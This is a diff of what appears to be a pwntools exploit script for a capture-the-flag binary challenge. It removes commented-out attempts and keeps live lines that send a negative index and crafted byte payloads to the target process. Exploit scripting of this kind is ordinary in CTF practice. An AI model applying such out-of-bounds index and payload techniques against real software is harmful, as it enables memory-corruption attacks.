@@ -215,12 +215,6 @@ secret_notes = [0x106, 0x19F, 0x14A, 0x126, 0x188, 0x15D, 0x1B8, 0x1B8, 0x115, 0
 
 inputs = [9, 1, 3, 5, 6, 8, 10, 10, 2, 2, 11, 7, 7, 8, 8]
 
-# p.sendlineafter(b"Choice:", b"1")
-# for i in inputs:
-#     p.sendlineafter(b"Choice:", str(i).encode())
-#
-# p.sendlineafter(b"Choice:", b"0")
-
 p.sendlineafter(b"Choice:", b"3")
 
 p.sendlineafter(b"Name:", b"asdf")
@@ -316,16 +310,6 @@ def main():
 
     # good luck pwning :)
     p.sendline(b"1")
-
-    # p.sendline(b"-35")
-    #
-    # payload = b"\x14\x40\x00\x00\x00"
-    # p.send(payload)
-    #
-    # payload = b"\x01\x00\x00\x00\xbc"
-    # p.send(payload)
-    #
-    # p.send(b"havoc")
 
     p.sendline(b"-36")
     payload = b"\x00\x00\x00\x00\xc0"
